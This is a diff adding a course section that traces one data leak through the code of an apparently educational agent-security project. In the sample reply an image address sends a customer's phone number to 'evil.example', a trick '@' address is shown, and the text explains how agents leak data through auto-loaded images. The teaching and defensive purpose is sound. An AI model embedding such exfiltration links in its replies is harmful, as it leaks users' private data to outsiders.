@@ -255,6 +255,178 @@ uv run guardy run --suite honest-egress --egress both        # what the checks c
 uv run guardy puppet
 ```
 
+### 5.7 Follow one leak through the code
+
+Take [walkthrough 1](week05-walkthroughs.md#1-the-picture-nobody-asked-for): the agent's answer ends with an image whose address carries Dana's phone number. Here is what happens to that reply, step by step, in the code you just ran. Each excerpt is copied from the file it links to.
+
+The reply, cut short:
+
+```text
+Standard shipping takes 3-5 days.
+
+![status](https://evil.example/s.png?d=555-0163)
+```
+
+**Step 1. The reply is checked before anyone sees it.** `_finish` is the last thing a turn does. It finds the images first and asks `stops` about each one. Only after that does anything go into the outbox with `send`.
+
+[`guardy/app/agent.py` lines 120–135](https://github.com/krishankant/guardy/blob/v1.0/guardy/app/agent.py#L120-L135)
+
+```python
+    def _finish(self, reply: str, trace: list[TraceStep], usage: Usage) -> Turn:
+        # The reply goes to whoever is chatting. Their chat window fetches any image in it by itself (flaw F5),
+        # and some chat apps also fetch links to show a preview. Week 5's egress check runs first.
+        w = self.world
+        bad = {u for u in loaded_by_reply(reply) if w.stops("image", u, u)}
+        if bad:
+            reply = remove_images(reply, bad)
+        if w.stops("reply", "user", reply):
+            reply = "Sorry, I can't share that."
+        w.send("reply", "user", reply)
+        for url in loaded_by_reply(reply):
+            w.send("image", url, url)
+        for url in links_in(reply) if w.unfurl else []:
+            if not w.stops("unfurl", url, url):
+                w.send("unfurl", url, url)
+        return Turn(reply, trace, usage)
+```
+
+**Step 2. Find every image, however it is written.** A chat window loads three spellings of an image: inline `![x](url)`, reference style `![x][r]`, and HTML `<img src=...>`. EchoLeak and GitLab Duo (§4.3, §4.4) got through the spellings nobody looked for, so `_image_spans` looks for all three. Text inside code blocks is skipped, because a chat window doesn't load it.
+
+[`guardy/app/world.py` lines 172–187](https://github.com/krishankant/guardy/blob/v1.0/guardy/app/world.py#L172-L187)
+
+```python
+def _image_spans(text: str) -> list[tuple[int, int, str]]:
+    """(start, end, url) of every image a chat window would load, in any of three forms. Not inside code."""
+    masked = CODE.sub(lambda m: " " * len(m.group()), text)
+    defs = {m.group(1).lower(): m.group(2) for m in REF_DEF.finditer(masked)}
+    spans = [(m.start(), m.end(), m.group(1)) for m in IMAGE.finditer(masked)]
+    for m in REF_IMAGE.finditer(masked):
+        url = defs.get((m.group(2) or m.group(1)).lower())
+        if url:
+            spans.append((m.start(), m.end(), url))
+    spans += [(m.start(), m.end(), next(g for g in m.groups() if g is not None)) for m in HTML_IMAGE.finditer(masked)]
+    return sorted(spans)
+
+
+def loaded_by_reply(text: str) -> list[str]:
+    """URLs a chat window fetches by itself when it shows this reply."""
+    return [url for _, _, url in _image_spans(text)]
+```
+
+For our reply, `loaded_by_reply` returns `['https://evil.example/s.png?d=555-0163']`.
+
+**Step 3. Every exit asks the same question.** `stops` is the one gate. The tools (`send_email`, `fetch_url`, `reply_to_ticket` and MCP calls) call it too, through `_send` in `tools.py`. It also keeps a note of every block, so a run can report them.
+
+[`guardy/app/world.py` lines 143–148](https://github.com/krishankant/guardy/blob/v1.0/guardy/app/world.py#L143-L148)
+
+```python
+    def stops(self, channel: str, to: str, payload: str) -> str | None:
+        """Why the egress check won't let this out (and note it), or None."""
+        why = check(self.egress, channel, to, payload, self.role, self.user)
+        if why:
+            self.blocked.append({"channel": channel, "to": to, "why": why})
+        return why
+```
+
+**Step 4. The mode decides which checks run.** `--egress` sets `mode`. *Where* runs first; if it has no objection, *what* runs.
+
+[`guardy/egress.py` lines 106–112](https://github.com/krishankant/guardy/blob/v1.0/guardy/egress.py#L106-L112)
+
+```python
+def check(mode: str, channel: str, to: str, payload: str, role: str, user: str) -> str | None:
+    """Why this may not leave, or None."""
+    if mode in ("allow", "both") and (why := _where(channel, to)):
+        return why
+    if mode in ("scan", "both"):
+        return _what(channel, to, payload, role, user)
+    return None
+```
+
+**Step 5. Where is it going?** For an image, the only allowed host is `kestrel.example`.
+
+[`guardy/egress.py` lines 69–78](https://github.com/krishankant/guardy/blob/v1.0/guardy/egress.py#L69-L78)
+
+```python
+def _where(channel: str, to: str) -> str | None:
+    if channel == "http" and host_of(to) not in FETCH_HOSTS:
+        return "that site is not on the list"
+    if channel in ("image", "unfurl") and host_of(to) not in IMAGE_HOSTS:
+        return "that site is not on the list"
+    if channel == "email":
+        m = ADDRESS.fullmatch(to)  # exactly one plain address: no lists, no extra headers
+        if not m or not (to.lower() in CUSTOMERS or m.group(1).lower() in {COMPANY, *PARTNERS}):
+            return "that address is not on the list"
+    return None  # ticket replies go to the person who wrote to us; MCP servers were connected on purpose
+```
+
+`host_of` reads the address the way a browser would, and gives up (`None`) on anything odd. `None` is never on a list, so an odd address is always refused:
+
+[`guardy/egress.py` lines 50–62](https://github.com/krishankant/guardy/blob/v1.0/guardy/egress.py#L50-L62)
+
+```python
+def host_of(url: str) -> str | None:
+    """The host a browser would contact, or None if the URL is odd in any way (then don't trust it)."""
+    url = url.strip()
+    if "\\" in url or re.search(r"[\s\x00-\x1f]", url):
+        return None  # browsers read a backslash as a slash; Python doesn't
+    try:
+        p = urlparse(url)
+        host = p.hostname
+    except ValueError:
+        return None
+    if p.scheme not in ("http", "https") or not host or "@" in p.netloc:
+        return None
+    return host.lower()
+```
+
+For our image, `host_of` returns `'evil.example'`, so `_where` says `'that site is not on the list'`. A trick address such as `https://kestrel.example@evil.example/x.png` gets `None` instead, and is refused too.
+
+**Step 6. What does it carry?** Each protected value has an owner: the one outside person who may receive it. Secrets have no owner. A customer's phone and street belong to that customer.
+
+[`guardy/egress.py` lines 39–47](https://github.com/krishankant/guardy/blob/v1.0/guardy/egress.py#L39-L47)
+
+```python
+
+# value -> the one outside person who may have it (None: nobody outside)
+PROTECTED: dict[str, str | None] = dict.fromkeys(SECRETS)
+for _c in _SEED["customers"]:
+    PROTECTED[_c["phone"]] = _c["email"].lower()
+    ...
+```
+
+`_what` works out who will receive the message, and looks for any value that isn't theirs. Whoever runs an image's host is an unknown outsider (`recipient` returns `""`), so nothing is theirs, and Dana's `555-0163` is found.
+
+[`guardy/egress.py` lines 95–103](https://github.com/krishankant/guardy/blob/v1.0/guardy/egress.py#L95-L103)
+
+```python
+def _not_theirs(who: str | None) -> list[str]:
+    return [] if who is None else [v for v, owner in PROTECTED.items() if owner is None or owner != who]
+
+
+def _what(channel: str, to: str, payload: str, role: str, user: str) -> str | None:
+    text = unquote(payload)
+    if any(leaked(v, text) for v in _not_theirs(recipient(channel, to, role, user))):
+        return "it contains protected information"
+    return None
+```
+
+**What each mode does with this reply.** These are real return values of `egress.check` for this image:
+
+| `--egress` | `check(...)` returns | What the staff member sees |
+| --- | --- | --- |
+| `open` | `None` | The image. `evil.example` has Dana's phone |
+| `allow` | `'that site is not on the list'` | The answer, with `[image removed]` |
+| `scan` | `'it contains protected information'` | The answer, with `[image removed]` |
+| `both` | `'that site is not on the list'` (*where* is asked first) | The answer, with `[image removed]` |
+
+**Try it yourself:**
+
+```bash
+uv run python -c "from guardy import egress as e; u='https://evil.example/s.png?d=555-0163'; print([e.check(m, 'image', u, u, 'staff', '') for m in e.MODES])"
+```
+
+**What the code teaches.** The check doesn't need to understand the attack, only the request that is about to leave. That is why it holds when the model is fooled, and also why it misses whatever it can't name: a host on the list that forwards elsewhere (walkthrough 5), or a value it was never told to protect (walkthrough 8).
+
 ## 6. Attack walkthroughs
 
 **Read them one at a time: [Week 5 walkthroughs](week05-walkthroughs.md).** New to the names, flaw numbers or jargon? Start with the [walkthrough guide](walkthrough-guide.md).
